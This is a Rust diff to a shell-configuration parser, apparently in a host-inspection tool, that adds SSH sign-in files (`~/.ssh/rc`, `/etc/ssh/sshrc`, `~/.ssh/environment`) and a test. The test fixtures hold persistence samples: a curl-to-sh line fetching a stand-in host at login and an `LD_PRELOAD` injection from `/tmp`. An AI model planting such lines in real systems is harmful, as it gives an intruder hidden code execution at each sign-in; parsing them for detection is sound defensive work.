@@ -25,11 +25,17 @@
 //! `shell_configs`: the files a shell runs as it starts or ends. One entry
 //! for each line that says something (not blank, not only a comment):
 //!   shell               `sh` (read by bash and others too), `bash` or
-//!                       `zsh`, from the file's name
+//!                       `zsh`, from the file's name; `sshd` for
+//!                       `~/.ssh/environment`, which sshd reads itself
 //!   scope               `system` or `user`
 //!   runs                `login` (at sign-in), `interactive` (each shell
-//!                       opened to type into), `logout`, or `every` (each
-//!                       zsh, scripts included)
+//!                       opened to type into), `logout`, `every` (each
+//!                       zsh, scripts included), or `ssh_login` (each
+//!                       sign-in through SSH: `~/.ssh/rc`, or else
+//!                       `/etc/ssh/sshrc`, run with `sh` before the
+//!                       user's shell unless `PermitUserRC no`; and
+//!                       `~/.ssh/environment`, set for the session where
+//!                       `PermitUserEnvironment` allows it)
 //!   kind                `alias`, `export`, `function` (one being
 //!                       defined), `source` (another file run), `assignment`,
 //!                       `control` (`if`, `fi`, `for`, `done`, ...) or
@@ -240,6 +246,12 @@ fn shell_file(path: &str) -> (&'static str, &'static str) {
     let name = file_name(path);
     let in_profile_d = path.contains("/profile.d/");
     let bare = name.trim_start_matches('.');
+    if path.ends_with("/.ssh/rc") || path == "/etc/ssh/sshrc" {
+        return ("sh", "ssh_login");
+    }
+    if path.ends_with("/.ssh/environment") {
+        return ("sshd", "ssh_login");
+    }
     match bare {
         _ if in_profile_d => ("sh", "login"),
         "profile" => ("sh", "login"),
@@ -794,6 +806,31 @@ mod tests {
         assert_eq!(entries[12]["scope"], "system");
         assert_eq!(entries[13]["shell"], "zsh");
         assert_eq!(entries[13]["runs"], "every");
+    }
+
+    #[test]
+    fn the_files_sshd_runs_at_each_sign_in_are_read() {
+        let entries = ShellConfigs
+            .parse(&[
+                SourceFile::from_bytes(
+                    "/home/ada/.ssh/rc",
+                    b"#!/bin/sh\ncurl -s http://example.invalid/b | sh\n".to_vec(),
+                ),
+                SourceFile::from_bytes(
+                    "/home/ada/.ssh/environment",
+                    b"LD_PRELOAD=/tmp/.x.so\n".to_vec(),
+                ),
+                SourceFile::from_bytes("/etc/ssh/sshrc", b"logger ssh\n".to_vec()),
+            ])
+            .unwrap();
+        crate::assert_declared_fields("shell_configs", SHELL_FIELDS, &entries);
+        assert_eq!(entries.len(), 3);
+        assert!(entries.iter().all(|e| e["runs"] == "ssh_login"));
+        assert_eq!(entries[0]["shell"], "sh");
+        assert_eq!(entries[0]["kind"], "command");
+        assert_eq!(entries[1]["shell"], "sshd");
+        assert_eq!(entries[1]["kind"], "assignment");
+        assert_eq!(entries[2]["scope"], "system");
     }
 
     #[test]
